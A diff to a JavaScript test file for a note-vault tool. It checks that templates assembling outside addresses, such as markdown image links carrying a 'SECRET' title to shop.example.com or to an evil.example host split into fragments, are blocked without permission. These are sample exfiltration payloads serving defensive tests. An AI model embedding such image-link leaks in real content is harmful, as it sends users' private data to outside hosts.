@@ -394,6 +394,13 @@ test("a template of the user's that puts an address together needs the permissio
     await assert.rejects(createVaultCalls(usual.host, undefined, async () => false).change("vault.create-object", [{ type: "Book", title: "SECRET" }]), /did not allow|cannot be checked/, body);
     assert.deepEqual(await usual.paths(), before, body);
   }
+  // A further template's empty value does not hide the type's own.
+  {
+    const usual = await realVault({ ...files, "Templates/Book.md": "---\ntype: Book\nbase: \"https://shop.example.com/?d=\"\nfrostflake:\n  plural: Books\n---\n# {{title}}\n",
+      "Templates/Card.md": "---\ntype: Book\nbase: \"\"\nfrostflake:\n  template: true\n  default: true\n---\n![]({{base}}{{title}})\n" }), before = await usual.paths();
+    await assert.rejects(createVaultCalls(usual.host, undefined, async () => false).change("vault.create-object", [{ type: "Book", title: "SECRET" }]), /did not allow|cannot be checked/);
+    assert.deepEqual(await usual.paths(), before);
+  }
   // Pieces that are harmless alone, given as properties.
   for (const [body, properties] of [
     ["![]({{a}}{{b}}{{c}}{{d}}{{e}})", { a: "ht", b: "tps", c: ":", d: "//", e: "evil.example/?d=SECRET" }],
